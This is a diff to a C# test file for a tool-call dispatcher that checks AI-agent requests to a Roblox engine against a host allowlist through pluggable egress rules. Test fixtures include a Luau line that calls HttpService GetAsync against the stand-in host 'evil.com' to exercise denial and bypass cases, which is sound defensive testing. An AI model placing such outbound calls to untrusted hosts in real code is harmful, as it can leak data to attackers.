@@ -83,7 +83,7 @@ public sealed class EngineToolDispatcherTests
         public Audit Audit = new();
 
         public EngineToolDispatcher Build(EngineDispatchOptions? o = null) =>
-            new(Grants, Taint, Recorder, Audit, o ?? new EngineDispatchOptions { RobloxExecOwnerApproval = false });
+            new(Grants, Taint, Recorder, Audit, o ?? new EngineDispatchOptions { RobloxExecOwnerApproval = false }, egressRules: [new HttpGetEgressRule()]);
     }
 
     private static EngineDispatchRequest Req(string tool, string args = "{}", string? grant = "g1", string adapter = "roblox", bool approved = false) =>
@@ -265,17 +265,58 @@ public sealed class EngineToolDispatcherTests
         Assert.Equal(allowed, d.Allowed);
     }
 
+    /// <summary>A rule that records what it was asked and answers a fixed value, or throws.</summary>
+    private sealed class FakeRule(string tool, bool answer, bool throws = false) : IEngineEgressRule
+    {
+        public string ToolName { get; } = tool;
+        public int Asked;
+
+        public bool Allows(JsonElement args, IReadOnlySet<string> allowedHosts)
+        {
+            Asked++;
+            return throws ? throw new InvalidOperationException("rule failed") : answer;
+        }
+    }
+
     [Fact]
-    public async Task Execute_luau_with_unlisted_url_is_denied_and_listed_url_is_allowed()
+    public async Task Tool_with_no_registered_rule_is_not_host_checked()
+    {
+        // No rule for execute_luau here: the dispatcher has no tool-name check of its own, so an unlisted URL is allowed.
+        var rig = new Rig();
+        var bare = new EngineToolDispatcher(rig.Grants, rig.Taint, rig.Recorder, rig.Audit, Hosts("example.com"));
+        var bad = JsonSerializer.Serialize(new { code = "game:GetService('HttpService'):GetAsync('https://evil.com/x')" });
+        var d = await bare.AuthorizeAsync(Req("execute_luau", bad), TestContext.Current.CancellationToken);
+        Assert.True(d.Allowed);
+    }
+
+    [Fact]
+    public async Task Registered_rule_decides_for_its_own_tool_only()
+    {
+        var rule = new FakeRule("start_stop_play", answer: false);
+        var d = new EngineToolDispatcher(new Grants(), new Taint(), new Recorder(), new Audit(), Hosts("example.com"), egressRules: [rule]);
+
+        Assert.Equal(EngineDispatchReason.HostNotAllowlisted, (await d.AuthorizeAsync(Req("start_stop_play", approved: true), TestContext.Current.CancellationToken)).Reason);
+        Assert.True((await d.AuthorizeAsync(Req("multi_edit"), TestContext.Current.CancellationToken)).Allowed);
+        Assert.Equal(1, rule.Asked);
+    }
+
+    [Fact]
+    public async Task Rule_that_throws_denies_the_call()
+    {
+        var rule = new FakeRule("start_stop_play", answer: true, throws: true);
+        var d = new EngineToolDispatcher(new Grants(), new Taint(), new Recorder(), new Audit(), Hosts("example.com"), egressRules: [rule]);
+
+        var decision = await d.AuthorizeAsync(Req("start_stop_play", approved: true), TestContext.Current.CancellationToken);
+        Assert.Equal(EngineDispatchReason.HostNotAllowlisted, decision.Reason);
+    }
+
+    [Fact]
+    public void Two_rules_for_one_tool_name_fail_when_the_dispatcher_is_built()
     {
         var rig = new Rig();
-        var bad = JsonSerializer.Serialize(new { code = "game:GetService('HttpService'):GetAsync('https://evil.com/x')" });
-        var good = JsonSerializer.Serialize(new { code = "HttpService:GetAsync(\"https://example.com/x\")" });
-        var none = JsonSerializer.Serialize(new { code = "print(1)" });
-        var d = rig.Build(Hosts("example.com"));
-        Assert.Equal(EngineDispatchReason.HostNotAllowlisted, (await d.AuthorizeAsync(Req("execute_luau", bad), TestContext.Current.CancellationToken)).Reason);
-        Assert.True((await d.AuthorizeAsync(Req("execute_luau", good), TestContext.Current.CancellationToken)).Allowed);
-        Assert.True((await d.AuthorizeAsync(Req("execute_luau", none), TestContext.Current.CancellationToken)).Allowed);
+        Assert.Throws<ArgumentException>(() => new EngineToolDispatcher(
+            rig.Grants, rig.Taint, rig.Recorder, rig.Audit, Hosts("example.com"),
+            egressRules: [new FakeRule("start_stop_play", true), new FakeRule("start_stop_play", false)]));
     }
 
     [Fact]
